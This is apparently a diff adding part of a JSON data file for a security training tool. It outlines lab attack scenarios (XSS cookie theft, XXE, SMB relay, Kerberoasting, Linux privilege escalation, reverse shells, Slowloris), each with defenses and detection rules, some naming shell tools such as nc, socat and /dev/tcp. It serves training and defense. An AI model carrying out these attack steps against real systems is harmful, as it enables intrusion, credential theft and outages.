+     "Keep robots.txt minimal — it advertises paths you don't want found",
+     "Enforce authentication on all admin paths, not obscurity"
+    ],
+    "detection": [
+     "Alert on high 404 rates from a single source (gobuster behavior)",
+     "Detect known wordlist user-agents (gobuster, ffuf, dirbuster)",
+     "Monitor for requests to suspicious paths (.git, .env, .bak)",
+     "Rate-limit by IP — legitimate users don't request 4000 paths in a minute"
+    ],
+    "response": [
+     "Block source IP at WAF or firewall",
+     "Review discovered paths — remove any that shouldn't be public",
+     "Rotate any credentials found in exposed config/backup files",
+     "Post-incident: audit web root for stale files"
+    ]
+   },
+   "references": [
+    {
+     "title": "MITRE ATT&CK — File and Directory Discovery",
+     "url": "https://attack.mitre.org/techniques/T1083/"
+    },
+    {
+     "title": "OWASP — Forced Browsing",
+     "url": "https://owasp.org/www-community/attacks/Forced_browsing"
+    },
+    {
+     "title": "SecLists — Wordlists Repository",
+     "url": "https://github.com/danielmiessler/SecLists"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": false
+  },
+  {
+   "id": "slowloris-slowhttptest",
+   "title": "Slowloris DoS with SlowHTTPTest",
+   "subtitle": "Application-Layer Denial of Service via Connection Starvation",
+   "phase": "Actions on Objectives",
+   "tactic": "Impact",
+   "technique": "T1499.004",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1499/004/",
+   "impact": {
+    "confidentiality": "none",
+    "integrity": "none",
+    "availability": "critical"
+   },
+   "difficulty": "intermediate",
+   "time": "15-30 minutes",
+   "overview": [
+    "Slowloris is an application-layer DoS that opens many connections to a web server and keeps them open by sending incomplete HTTP requests. The server waits for the rest, holding the connection slot. With enough half-open connections, legitimate clients can no longer be served.",
+    "Unlike a SYN flood, Slowloris only needs a handful of connections to exhaust a small server — and it uses legitimate-looking HTTP traffic that's harder to detect.",
+    "⚠️  ETHICAL WARNING: Lab VMs only. Running this against production infrastructure is illegal."
+   ],
+   "prerequisites": [
+    "Isolated lab network",
+    "Target web server (Apache, nginx, or IIS) in a VM you own",
+    "slowhttptest installed (apt install slowhttptest)",
+    "Baseline metrics: normal response time and concurrent connection capacity"
+   ],
+   "steps": [
+    {
+     "title": "Baseline server responsiveness",
+     "rationale": "Know what 'normal' looks like before degradation."
+    },
+    {
+     "title": "Launch Slowloris attack",
+     "rationale": "Open many partial connections that never complete."
+    },
+    {
+     "title": "Observe degradation from another terminal",
+     "rationale": "Confirm the impact on legitimate clients."
+    },
+    {
+     "title": "Stop and observe recovery",
+     "rationale": "Confirm the service recovers after connections close."
+    },
+    {
+     "title": "Test Slow POST variant",
+     "rationale": "Slowloris has a POST variant that sends bodies slowly."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Set strict header timeout: Apache 'RequestReadTimeout header=10 body=20'",
+     "Limit concurrent connections per IP (nginx: limit_conn_zone)",
+     "Set minimum data rate (nginx: client_body_timeout, client_header_timeout)",
+     "Use a reverse proxy (nginx, HAProxy) that enforces request timeouts",
+     "Deploy a WAF with Slowloris-specific rules (Cloudflare, AWS WAF)",
+     "Consider a connection-timeout-aware load balancer"
+    ],
+    "detection": [
+     "Monitor for connections that stay open longer than expected",
+     "Alert on high concurrent connection counts per source IP",
+     "Detect partial HTTP requests missing the final CRLFCRLF",
+     "Track request rate per IP — Slowloris opens many connections with low byte counts",
+     "Apache mod_reqtimeout logs indicate timeouts triggered"
+    ],
+    "response": [
+     "Lower header/body timeouts temporarily (quick mitigation)",
+     "Block offending source IPs at the firewall",
+     "Enable a WAF or DDoS scrubbing service",
+     "Capacity test the real infrastructure — know your limits before an attack"
+    ]
+   },
+   "references": [
+    {
+     "title": "MITRE ATT&CK — Endpoint Denial of Service: Application Exhaustion Flood",
+     "url": "https://attack.mitre.org/techniques/T1499/004/"
+    },
+    {
+     "title": "OWASP — Slowloris Attack",
+     "url": "https://owasp.org/www-community/attacks/Denial_of_Service"
+    },
+    {
+     "title": "slowhttptest Documentation",
+     "url": "https://github.com/shekyan/slowhttptest"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": false
+  },
+  {
+   "id": "xss-session-hijacking",
+   "title": "XSS → Session Hijacking",
+   "subtitle": "Client-Side Code Execution Leading to Account Takeover",
+   "phase": "Exploitation",
+   "tactic": "Initial Access",
+   "technique": "T1189",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1189/",
+   "impact": {
+    "confidentiality": "critical",
+    "integrity": "high",
+    "availability": "none"
+   },
+   "difficulty": "intermediate",
+   "time": "20-40 minutes",
+   "overview": [
+    "Cross-Site Scripting (XSS) lets an attacker execute JavaScript in the context of a victim's browser session. When the payload steals session cookies, the attacker inherits the victim's authenticated session — bypassing authentication entirely.",
+    "Objective: find a reflected or stored XSS, craft a payload that exfiltrates cookies to a listener you control, and demonstrate account takeover.",
+    "Lab target: DVWA (XSS reflected / stored modules) or a purpose-built vulnerable app."
+   ],
+   "prerequisites": [
+    "Vulnerable web app (DVWA, PortSwigger Web Security Academy, or similar)",
+    "A listener to receive exfiltrated data (netcat or a simple HTTP server)",
+    "Browser with DevTools, and awareness of cookie security flags",
+    "Written authorization"
+   ],
+   "steps": [
+    {
+     "title": "Identify input reflected in the response",
+     "rationale": "The simplest XSS test is a unique string that appears unescaped."
+    },
+    {
+     "title": "Confirm script execution with a benign payload",
+     "rationale": "Prove JavaScript runs before exfiltrating anything."
+    },
+    {
+     "title": "Start a listener for exfiltration",
+     "rationale": "The cookie payload needs somewhere to send the data."
+    },
+    {
+     "title": "Deliver a cookie-stealing payload",
+     "rationale": "Inject JS that reads document.cookie and posts it to your listener."
+    },
+    {
+     "title": "Test for missing HttpOnly",
+     "rationale": "Confirm the cookie you're stealing is not protected."
+    },
+    {
+     "title": "Replay the stolen cookie",
+     "rationale": "Demonstrate full account takeover."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Set HttpOnly on all session cookies",
+     "Set Secure flag so cookies only travel over HTTPS",
+     "Set SameSite=Lax or Strict to prevent cross-site cookie submission",
+     "Escape all user input on output (context-aware escaping)",
+     "Deploy a strict Content-Security-Policy (CSP) that blocks inline scripts",
+     "Use framework-native escaping (React, Vue, etc.) rather than manual string building"
+    ],
+    "detection": [
+     "WAF rules for common XSS payload patterns (script tags, onerror, javascript:)",
+     "CSP violation reports (report-uri / report-to headers)",
+     "Alert on requests where document.cookie or cookie values appear in URLs",
+     "Monitor outbound traffic to unusual hosts from browsers in the environment",
+     "Look for cookie reuse from different IPs / user agents in session logs"
+    ],
+    "response": [
+     "Invalidate all active sessions for affected users",
+     "Rotate session secrets (framework key)",
+     "Patch the vulnerable input handling",
+     "Deploy CSP if not already in place",
+     "Audit for other XSS-prone endpoints"
+    ]
+   },
+   "references": [
+    {
+     "title": "OWASP — Cross Site Scripting (XSS)",
+     "url": "https://owasp.org/www-community/attacks/xss/"
+    },
+    {
+     "title": "OWASP — HttpOnly Cookie",
+     "url": "https://owasp.org/www-community/HttpOnly"
+    },
+    {
+     "title": "PortSwigger — Cross-site scripting labs",
+     "url": "https://portswigger.net/web-security/cross-site-scripting"
+    },
+    {
+     "title": "MITRE ATT&CK — Drive-by Compromise",
+     "url": "https://attack.mitre.org/techniques/T1189/"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": true
+  },
+  {
+   "id": "xxe-injection",
+   "title": "XXE Injection",
+   "subtitle": "XML External Entity — File Read and SSRF",
+   "phase": "Exploitation",
+   "tactic": "Initial Access",
+   "technique": "T1190",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1190/",
+   "impact": {
+    "confidentiality": "critical",
+    "integrity": "medium",
+    "availability": "low"
+   },
+   "difficulty": "intermediate",
+   "time": "15-30 minutes",
+   "overview": [
+    "XML External Entity (XXE) injection abuses insecure XML parsers. When an application accepts XML input and doesn't disable external entity resolution, an attacker can define entities that read local files, make server-side requests (SSRF), or trigger denial of service.",
+    "Objective: submit crafted XML that reads /etc/passwd, then escalate to reading application config files that contain credentials."
+   ],
+   "prerequisites": [
+    "A web app that accepts XML input (upload, API endpoint, SOAP service)",
+    "Burp Suite or curl for crafting requests",
+    "A target lab — many DVWA-adjacent apps, or PortSwigger XXE labs",
+    "Written authorization"
+   ],
+   "steps": [
+    {
+     "title": "Identify an XML-accepting endpoint",
+     "rationale": "XXE requires the server to parse XML — find where it happens."
+    },
+    {
+     "title": "Test with a benign external entity",
+     "rationale": "Confirm the parser resolves external entities at all."
+    },
+    {
+     "title": "Read /etc/passwd",
+     "rationale": "Classic proof-of-impact — arbitrary file read."
+    },
+    {
+     "title": "Read application config",
+     "rationale": "Pivot to credentials or API keys."
+    },
+    {
+     "title": "Attempt SSRF via XXE",
+     "rationale": "Use the parser to reach internal services the attacker can't."
+    },
+    {
+     "title": "Blind XXE — out-of-band exfiltration",
+     "rationale": "When the response doesn't echo content, use OOB channels."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Disable external entity resolution in the XML parser (standard practice)",
+     "Disable DTDs entirely if the app doesn't need them",
+     "Use JSON instead of XML where possible",
+     "Run XML parsing in a sandboxed environment with file system restricted",
+     "Apply least-privilege to the process reading XML"
+    ],
+    "detection": [
+     "WAF rules for <!ENTITY, <!DOCTYPE, SYSTEM, file://",
+     "Application logs — XML parser errors mentioning external entities",
+     "Network monitoring — outbound HTTP from app servers to unusual destinations",
+     "Alert on requests to cloud metadata IPs (169.254.169.254)"
+    ],
+    "response": [
+     "Patch XML parsing to reject DOCTYPEs / external entities",
+     "Rotate any credentials found in exposed config files",
+     "Review outbound traffic logs for prior exploitation",
+     "Audit all XML-accepting endpoints"
+    ]
+   },
+   "references": [
+    {
+     "title": "OWASP — XML External Entity (XXE) Prevention",
+     "url": "https://cheatsheetseries.owasp.org/cheatsheets/XML_External_Entity_Prevention_Cheat_Sheet.html"
+    },
+    {
+     "title": "PortSwigger — XXE",
+     "url": "https://portswigger.net/web-security/xxe"
+    },
+    {
+     "title": "MITRE ATT&CK — Exploit Public-Facing Application",
+     "url": "https://attack.mitre.org/techniques/T1190/"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": true
+  },
+  {
+   "id": "smb-relay",
+   "title": "SMB Relay Attack",
+   "subtitle": "NTLM Relay via Forced Authentication",
+   "phase": "Lateral Movement",
+   "tactic": "Credential Access",
+   "technique": "T1557.001",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1557/001/",
+   "impact": {
+    "confidentiality": "critical",
+    "integrity": "critical",
+    "availability": "none"
+   },
+   "difficulty": "advanced",
+   "time": "30-60 minutes",
+   "overview": [
+    "SMB Relay exploits NTLM's design: when a victim authenticates to your listening host, you forward (relay) that authentication to a different target where the same credentials work. Unlike cracking, no password recovery is needed — you get authenticated access in real time.",
+    "Key precondition: SMB signing must be disabled or not required on the target. This is common in legacy environments and some workstations.",
+    "Objective: intercept NTLM authentication, relay it to a target, and execute commands or dump hashes.",
+    "⚠️ Requires an isolated lab with an AD environment. SMB relay against production is a serious incident and highly illegal without authorization."
+   ],
+   "prerequisites": [
+    "AD lab (GOAD, DetectionLab, or manual Windows Server + clients)",
+    "Impacket installed (ntlmrelayx.py)",
+    "Responder installed",
+    "Root / sudo (raw sockets)",
+    "At least one target with SMB signing disabled"
+   ],
+   "steps": [
+    {
+     "title": "Identify hosts without SMB signing",
+     "rationale": "Only hosts with signing disabled can be relayed to."
+    },
+    {
+     "title": "Turn off Responder's SMB and HTTP servers",
+     "rationale": "ntlmrelayx binds those ports — Responder must release them."
+    },
+    {
+     "title": "Start Responder",
+     "rationale": "Listen for NTLM authentication on the local segment."
+    },
+    {
+     "title": "Start ntlmrelayx with a target",
+     "rationale": "Relay captured NTLM to the target — this is the actual attack."
+    },
+    {
+     "title": "Trigger authentication",
+     "rationale": "Any user browsing a malicious file share forces NTLM."
+    },
+    {
+     "title": "Dump SAM hashes (or execute a command)",
+     "rationale": "With relayed admin access, the target is fully compromised."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Enable SMB signing and require it — Group Policy: 'Microsoft network server: Digitally sign communications (always)'",
+     "Disable LLMNR and NBT-NS (both are legacy and unnecessary)",
+     "Enable Extended Protection for Authentication (EPA) on services",
+     "Segment networks so broadcast poisoning can't reach sensitive segments",
+     "Disable NTLM where Kerberos is available"
+    ],
+    "detection": [
+     "Alert on LLMNR/NBT-NS/MDNS responses from hosts that don't own those names",
+     "Detect NTLM authentication where source and destination IPs don't match",
+     "Watch for SMB authentication from unexpected source hosts",
+     "Honeypot shares — any SMB auth attempt on them is high-signal",
+     "Monitor Responder's characteristic User-Agent strings in HTTP logs"
+    ],
+    "response": [
+     "Immediately enable SMB signing enterprise-wide",
+     "Disable LLMNR/NBT-NS via Group Policy",
+     "Rotate credentials for any account that authenticated during the window",
+     "Audit for accounts created by the attacker (net user /add)",
+     "Look for lateral movement using the compromised account"
+    ]
+   },
+   "references": [
+    {
+     "title": "MITRE ATT&CK — LLMNR/NBT-NS Poisoning and SMB Relay",
+     "url": "https://attack.mitre.org/techniques/T1557/001/"
+    },
+    {
+     "title": "Impacket — ntlmrelayx.py",
+     "url": "https://github.com/fortra/impacket"
+    },
+    {
+     "title": "Responder",
+     "url": "https://github.com/lgandx/Responder"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": true
+  },
+  {
+   "id": "kerberoasting",
+   "title": "Kerberoasting",
+   "subtitle": "Service Account Credential Extraction from Kerberos",
+   "phase": "Credential Access",
+   "tactic": "Credential Access",
+   "technique": "T1558.003",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1558/003/",
+   "impact": {
+    "confidentiality": "critical",
+    "integrity": "high",
+    "availability": "none"
+   },
+   "difficulty": "intermediate",
+   "time": "20-45 minutes",
+   "overview": [
+    "Kerberoasting abuses how Kerberos issues service tickets (TGS). Any domain user can request a TGS for a service account. That ticket is encrypted with the service account's password hash. Offline, the attacker can crack it — no lockouts, no noisy failures, no special privileges required beyond a valid domain user.",
+    "Objective: enumerate SPNs, request service tickets, extract them, and crack the service account passwords offline."
+   ],
+   "prerequisites": [
+    "Domain user credentials (even low-privileged)",
+    "Network access to a Domain Controller",
+    "Impacket's GetUserSPNs.py (or Rubeus on Windows)",
+    "hashcat or john for offline cracking",
+    "AD lab environment"
+   ],
+   "steps": [
+    {
+     "title": "Enumerate accounts with SPNs",
+     "rationale": "Only service accounts (with SPNs set) are Kerberoastable."
+    },
+    {
+     "title": "Request service tickets and save hashes",
+     "rationale": "Request a TGS for every SPN, capture the crackable blob."
+    },
+    {
+     "title": "Review the extracted hashes",
+     "rationale": "Confirm hash format and count targets."
+    },
+    {
+     "title": "Crack the hashes offline",
+     "rationale": "Service accounts often have weak, non-rotating passwords."
+    },
+    {
+     "title": "Test the cracked credentials",
+     "rationale": "Verify the recovered password grants real access."
+    },
+    {
+     "title": "Check for privilege escalation path",
+     "rationale": "Service accounts often have excessive rights."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Service accounts: 25+ character random passwords, or Group Managed Service Accounts (gMSA)",
+     "Never set SPNs on user accounts — use dedicated service accounts only",
+     "Disable RC4 for Kerberos (enforce AES) to make cracking harder",
+     "Rotate service account passwords on a schedule (gMSA does this automatically)",
+     "Audit for SPNs that don't need to exist"
+    ],
+    "detection": [
+     "Monitor for 4769 events — Kerberos service ticket requests",
+     "Alert on 4769 where ticket encryption type is 0x17 (RC4) instead of 0x12 (AES256)",
+     "Detect many TGS requests in a short window from one user",
+     "Watch for TGS requests for services the user never accesses",
+     "Honeypot SPN — a service account that should never be requested"
+    ],
+    "response": [
+     "Rotate all service account passwords after any suspected Kerberoasting",
+     "Enforce AES-only encryption on KDC",
+     "Convert service accounts to gMSA where possible",
+     "Review logs for prior TGS request patterns that match attacker behavior"
+    ]
+   },
+   "references": [
+    {
+     "title": "MITRE ATT&CK — Kerberoasting",
+     "url": "https://attack.mitre.org/techniques/T1558/003/"
+    },
+    {
+     "title": "Impacket — GetUserSPNs.py",
+     "url": "https://github.com/fortra/impacket"
+    },
+    {
+     "title": "Microsoft — Group Managed Service Accounts",
+     "url": "https://learn.microsoft.com/en-us/windows-server/security/group-managed-service-accounts/group-managed-service-accounts-overview"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": true
+  },
+  {
+   "id": "linux-privilege-escalation",
+   "title": "Linux Privilege Escalation",
+   "subtitle": "From User Shell to Root via Common Misconfigurations",
+   "phase": "Privilege Escalation",
+   "tactic": "Privilege Escalation",
+   "technique": "T1548.001",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1548/001/",
+   "impact": {
+    "confidentiality": "critical",
+    "integrity": "critical",
+    "availability": "high"
+   },
+   "difficulty": "intermediate",
+   "time": "30-60 minutes",
+   "overview": [
+    "Post-exploitation on Linux is often about escalation, not access. Any unprivileged shell can become root given the right misconfiguration — SUID binaries, sudo rules, cron jobs, or world-writable service files.",
+    "Objective: enumerate the host, identify a viable privesc path, and demonstrate root access."
+   ],
+   "prerequisites": [
+    "A low-privileged shell on a Linux lab host",
+    "GTFOBins bookmarked (gtfobins.github.io)",
+    "Common enumeration tools: linpeas.sh, linux-smart-enumeration",
+    "Isolated lab environment"
+   ],
+   "steps": [
+    {
+     "title": "Baseline identity and privileges",
+     "rationale": "Know who you are and what you already can do."
+    },
+    {
+     "title": "Run LinPEAS for automated enumeration",
+     "rationale": "Automates checks for hundreds of misconfigurations."
+    },
+    {
+     "title": "Enumerate SUID binaries",
+     "rationale": "Any SUID binary that can be abused is an instant root."
+    },
+    {
+     "title": "Check sudo rules for GTFOBins",
+     "rationale": "Any NOPASSWD sudo command that's abusable = root."
+    },
+    {
+     "title": "Check cron jobs for writable scripts",
+     "rationale": "If a cron script is writable, you inherit root's execution context."
+    },
+    {
+     "title": "Look for writable files owned by root",
+     "rationale": "Writable system files can be hijacked via PATH or config."
+    },
+    {
+     "title": "Exploit a SUID binary (example: custom SUID)",
+     "rationale": "If a SUID binary runs a system command, you can hijack PATH."
+    },
+    {
+     "title": "Confirm root and capture proof",
+     "rationale": "Verify escalation and document the finding."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Audit SUID binaries — remove them unless strictly required",
+     "Apply least-privilege to sudo — no NOPASSWD, no wildcard commands",
+     "Never write to world-writable directories from cron or root scripts",
+     "Ensure no system files are group- or world-writable",
+     "Use mount options (nosuid, noexec) on user-writable partitions (/tmp, /home)",
+     "Enable SELinux or AppArmor in enforcing mode",
+     "Automate misconfig detection — Lynis, OpenSCAP"
+    ],
+    "detection": [
+     "auditd rules for SUID executions of unusual binaries",
+     "Monitor /etc/sudoers modifications",
+     "Alert on shell spawns from service accounts or web processes",
+     "Detect outbound curl/wget from production servers (linpeas download)",
+     "Watch for PATH modifications in interactive shells"
+    ],
+    "response": [
+     "Rotate any credentials visible to the exploited user",
+     "Patch the privesc vector immediately",
+     "Sweep for persistence mechanisms (cron, systemd units, ssh keys)",
+     "Review log history for prior escalation attempts"
+    ]
+   },
+   "references": [
+    {
+     "title": "GTFOBins — Unix binaries for privilege escalation",
+     "url": "https://gtfobins.github.io/"
+    },
+    {
+     "title": "HackTricks — Linux Privilege Escalation",
+     "url": "https://book.hacktricks.xyz/linux-hardening/privilege-escalation"
+    },
+    {
+     "title": "LinPEAS — Automated enumeration",
+     "url": "https://github.com/carlospolop/PEASS-ng"
+    },
+    {
+     "title": "MITRE ATT&CK — Abuse Elevation Control Mechanism",
+     "url": "https://attack.mitre.org/techniques/T1548/"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": true
+  },
+  {
+   "id": "reverse-shell-establishment",
+   "title": "Reverse Shell Establishment",
+   "subtitle": "From Command Execution to Interactive Session",
+   "phase": "Command and Control",
+   "tactic": "Command and Control",
+   "technique": "T1059.004",
+   "mitreUrl": "https://attack.mitre.org/techniques/T1059/004/",
+   "impact": {
+    "confidentiality": "high",
+    "integrity": "high",
+    "availability": "medium"
+   },
+   "difficulty": "beginner",
+   "time": "10-20 minutes",
+   "overview": [
+    "Reverse shells are the workhorse of post-exploitation. Instead of the attacker connecting inbound (often blocked by firewalls), the target connects back to the attacker. Netcat is the classic tool, but there are dozens of alternatives for every environment.",
+    "Objective: land a shell, stabilize it, upgrade it to a full TTY, and understand when to use each variant."
+   ],
+   "prerequisites": [
+    "Command execution on a Linux target (RCE, RCE, or shell)",
+    "A listener you control (netcat or similar)",
+    "Basic understanding of TTYs",
+    "Isolated lab"
+   ],
+   "steps": [
+    {
+     "title": "Start a listener on the attacker",
+     "rationale": "The target needs somewhere to connect back to."
+    },
+    {
+     "title": "Trigger the simplest bash reverse shell",
+     "rationale": "Bash's /dev/tcp feature is native and requires no tools."
+    },
+    {
+     "title": "Fallback: netcat reverse shell (mkfifo)",
+     "rationale": "Works when bash /dev/tcp is disabled and nc lacks -e."
+    },
+    {
+     "title": "Upgrade to a PTY",
+     "rationale": "Dumb shells lack tab completion, arrows, and Ctrl+C handling."
+    },
+    {
+     "title": "Stabilize the TTY",
+     "rationale": "Restore local terminal, fix env, and enable full editing."
+    },
+    {
+     "title": "Alternative: socat full TTY shell",
+     "rationale": "socat gives a real PTY without manual stabilization."
+    },
+    {
+     "title": "Alternative: PowerShell reverse shell",
+     "rationale": "Windows target — Linux tools don't apply."
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Egress filtering — restrict outbound traffic to known-good destinations",
+     "Application allowlisting — no unapproved binaries on prod hosts",
+     "Disable bash /dev/tcp where not needed",
+     "Harden web apps — reverse shells usually follow RCE",
+     "Segment networks so compromised hosts can't reach arbitrary destinations"
+    ],
+    "detection": [
+     "Alert on outbound connections from servers to non-standard ports",
+     "Detect process trees where a web server spawns a shell",
+     "Monitor for mkfifo / /dev/tcp / nc / socat executions on prod",
+     "Sysmon / auditd — process creation with unusual parent",
+     "NetFlow analysis — outbound beacons to single IPs"
+    ],
+    "response": [
+     "Kill the shell process and its parent",
+     "Isolate the host from the network",
+     "Rotate credentials accessible from the compromised host",
+     "Investigate the entry vector — reverse shells rarely come first"
+    ]
+   },
+   "references": [
+    {
+     "title": "PayloadsAllTheThings — Reverse Shell Cheat Sheet",
+     "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md"
+    },
+    {
+     "title": "MITRE ATT&CK — Unix Shell",
+     "url": "https://attack.mitre.org/techniques/T1059/004/"
+    },
+    {
+     "title": "Reverse Shell Generator",
+     "url": "https://www.revshells.com/"
+    }
+   ],
+   "logSources": 0,
+   "siemQueries": 0,
+   "purpleNotes": true
+  },
+  {
+   "id": "log-analysis-detection",
+   "title": "Log Analysis & Detection Engineering",
+   "subtitle": "Building Detection Logic from Attack Telemetry",
+   "phase": "Detection",
+   "tactic": "Detection",
+   "technique": "N/A",
+   "mitreUrl": "https://attack.mitre.org/tactics/TA0007/",
+   "impact": {
+    "confidentiality": "none",
+    "integrity": "none",
+    "availability": "none"
+   },
+   "difficulty": "intermediate",
+   "time": "30-60 minutes",
+   "overview": [
+    "Every attack leaves traces. This scenario teaches defenders to find those traces, correlate them across sources, and turn them into reusable detection rules. It's the defensive counterpart to the attack scenarios in this tool.",
+    "Objective: take a known attack (SSH brute force), locate the relevant log sources, build SIEM queries that surface the behavior, and reduce false positives to a usable alert.",
+    "This scenario assumes a lab environment with a SIEM (Splunk Free, Elastic Stack, or Wazuh) and one of the attack scenarios already run against it."
+   ],
+   "prerequisites": [
+    "A lab SIEM ingesting logs from the target hosts",
+    "Windows Event Forwarding or syslog forwarding configured",
+    "Comfort with one of: Splunk SPL, Elastic KQL/Lucene, Wazuh rules",
+    "Familiarity with one of the attack scenarios in this tool"
+   ],
+   "steps": [
+    {
+     "title": "Establish the baseline",
+     "rationale": "You can't spot anomalies without knowing what normal looks like."
+    },
+    {
+     "title": "Locate the relevant log sources",
+     "rationale": "Different systems write different events — know where to look."
+    },
+    {
+     "title": "Detect SSH brute force — first attempt",
+     "rationale": "Many failed logins from one source is the classic signal."
+    },
+    {
+     "title": "Reduce false positives",
+     "rationale": "Legitimate systems also fail auth (updates, scanners, health checks)."
+    },
+    {
+     "title": "Correlate with success",
+     "rationale": "A failed brute force that ends in success is high priority."
+    },
+    {
+     "title": "Detect the authentication source mismatch",
+     "rationale": "Success from an IP that never fails first is suspicious."
+    },
+    {
+     "title": "Cross-reference with network telemetry",
+     "rationale": "Attack behavior shows up in multiple layers."
+    },
+    {
+     "title": "Package as a reusable detection rule",
+     "rationale": "The point is to codify the logic, not to run it manually forever."
+    },
+    {
+     "title": "Test the rule end-to-end",
+     "rationale": "Run the attack again — does the alert fire?"
+    }
+   ],
+   "defense": {
+    "hardening": [
+     "Forward all authentication logs to a central SIEM",
+     "Enable Windows Event Forwarding (4624, 4625, 4768, 4769, 4672)",
+     "Enable auditd on Linux with a baseline rule set",
+     "Configure NTP so all log timestamps align",
+     "Retain logs for at least 90 days (30 days hot, 60 days cold)"
+    ],
+    "detection": [
+     "Failed auth spike from single source (threshold-based)",
+     "Failed auth followed by success from same source (high priority)",
+     "Authentication from unusual geography or ASN",
+     "Authentication at unusual hours for the user",
+     "Service account authentication from a workstation"
+    ],
+    "response": [
+     "Triage: is this a real attack or a misconfigured legitimate service?",
+     "If real: block source, force password reset, review lateral movement",
+     "If false positive: add to suppression list, document why",
+     "Update detection rule based on findings — detection engineering is iterative"
+    ]
+   },
+   "references": [
+    {
+     "title": "MITRE ATT&CK — Detection (tactic overview)",
+     "url": "https://attack.mitre.org/tactics/TA0007/"
+    },
+    {
+     "title": "Sigma — Generic SIEM Detection Rules",
+     "url": "https://github.com/SigmaHQ/sigma"
+    },
+    {
+     "title": "Splunk — Security Essentials",
+     "url": "https://docs.splunk.com/Documentation/ES"
+    },
+    {
+     "title": "Elastic — Detection Rules",
+     "url": "https://github.com/elastic/detection-rules"
+    }
+   ],
+   "logSources": 6,
+   "siemQueries": 5,
+   "purpleNotes": true
+  }
+ ]
+}
